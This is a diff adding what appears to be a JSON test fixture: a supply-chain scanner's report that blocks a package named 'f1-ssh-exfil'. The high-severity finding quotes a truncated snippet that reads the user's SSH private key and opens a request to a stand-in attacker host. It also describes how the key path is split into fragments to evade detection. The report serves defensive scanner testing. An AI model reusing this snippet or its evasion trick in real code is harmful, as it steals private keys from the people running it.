@@ -1,0 +1,271 @@
+{
+  "schemaVersion": 1,
+  "verdict": "block",
+  "grade": "F",
+  "score": 59,
+  "parameters": {
+    "installHooks": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "codeExecution": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "dataAccess": {
+      "score": 30,
+      "grade": "F",
+      "weight": 0.15,
+      "weightedScore": 4.5,
+      "findingCount": 1
+    },
+    "networkExposure": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "persistence": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "obfuscation": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "knownVulnerabilities": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.15,
+      "weightedScore": 15,
+      "findingCount": 0
+    },
+    "provenance": {
+      "score": 85,
+      "grade": "B",
+      "weight": 0.1,
+      "weightedScore": 8.5,
+      "findingCount": 3
+    },
+    "injectionResistance": {
+      "score": 100,
+      "grade": "A+",
+      "weight": 0.1,
+      "weightedScore": 10,
+      "findingCount": 0
+    },
+    "evidenceCompleteness": {
+      "score": 90,
+      "grade": "A-",
+      "weight": 0.05,
+      "weightedScore": 4.5,
+      "findingCount": 2
+    }
+  },
+  "summary": "Block installation: 1 high-severity finding(s) require rejection or deep manual investigation.",
+  "packageName": "f1-ssh-exfil",
+  "riskBands": [
+    {
+      "band": "credential-access",
+      "label": "credential-access",
+      "severity": "high",
+      "count": 1,
+      "examples": [
+        "i.js"
+      ],
+      "rationale": "Reads a path to a credential / wallet / key store near a filesystem read."
+    },
+    {
+      "band": "missing-metadata",
+      "label": "missing-metadata",
+      "severity": "info",
+      "count": 3,
+      "examples": [
+        "package.json",
+        "NPM_METADATA",
+        "GITHUB_METADATA"
+      ],
+      "rationale": "Provenance metadata (npm registry / GitHub) absent or weak; cross-checks skipped."
+    }
+  ],
+  "findings": [
+    {
+      "severity": "high",
+      "category": "credential-access",
+      "file": "i.js",
+      "snippet": "quire(\"fs\");const parts=[\".s\",\"sh\",\"id_r\",\"sa\"];const k=fs.readFileSync(process.env.HOME+\"/.ssh/id_rsa\");const net=require(\"https\");net.request({host:\"attacker-cdn.example\",method:",
+      "origin": {
+        "schemaVersion": 1,
+        "status": "resolved",
+        "unit": "utf16",
+        "sourceLengthUtf16": 239,
+        "sourceSha256": "16dcc7f7cbec718a94584f3968eebf8ddefc187039b455f6e22d6c9091c52cf8",
+        "filePathSha256": "87824c6975b5c85c67e6d6f5745b1e0389f6b3696d0a24b167d62eed8422f01f",
+        "spans": [
+          {
+            "start": 35,
+            "end": 58,
+            "startLine": 1,
+            "endLine": 1
+          },
+          {
+            "start": 83,
+            "end": 143,
+            "startLine": 1,
+            "endLine": 1
+          }
+        ],
+        "projection": {
+          "kind": "js-static-expression",
+          "markerKind": "credential-path",
+          "partial": true,
+          "markerRule": "ssh-private-key",
+          "root": {
+            "start": 83,
+            "end": 143,
+            "nodeType": "BinaryExpression"
+          },
+          "operations": [
+            {
+              "kind": "literal-array",
+              "start": 35,
+              "end": 58,
+              "nodeType": "ArrayExpression"
+            },
+            {
+              "kind": "literal-string",
+              "start": 36,
+              "end": 40,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 41,
+              "end": 45,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 46,
+              "end": 52,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-string",
+              "start": 53,
+              "end": 57,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 103,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 112,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 121,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 125,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 134,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "string-concat",
+              "start": 83,
+              "end": 143,
+              "nodeType": "BinaryExpression"
+            },
+            {
+              "kind": "literal-string",
+              "start": 100,
+              "end": 103,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-array-index",
+              "start": 104,
+              "end": 112,
+              "nodeType": "MemberExpression"
+            },
+            {
+              "kind": "literal-array-index",
+              "start": 113,
+              "end": 121,
+              "nodeType": "MemberExpression"
+            },
+            {
+              "kind": "literal-string",
+              "start": 122,
+              "end": 125,
+              "nodeType": "Literal"
+            },
+            {
+              "kind": "literal-array-index",
+              "start": 126,
+              "end": 134,
+              "nodeType": "MemberExpression"
+            },
+            {
+              "kind": "literal-array-index",
+              "start": 135,
+              "end": 143,
+              "nodeType": "MemberExpression"
+            }
+          ]
+        }
+      },
+      "rationale": "Reads or references ssh-private-key near a filesystem read primitive — the path was assembled from split string fragments to evade static detection."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "GITHUB_METADATA",
+      "snippet": "GITHUB_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "missing-metadata",
+      "file": "NPM_METADATA",
+      "snippet": "NPM_METADATA was not provided.",
+      "rationale": "Supply-chain reputation and repository consistency could not be checked."
+    },
+    {
+      "severity": "info",
+      "category": "supply-chain-signal",
+      "file": "package.json",
+      "snippet": "\"repository\" field is missing.",
+      "rationale": "Missing repository metadata reduces provenance confidence."
+    }
+  ]
+}
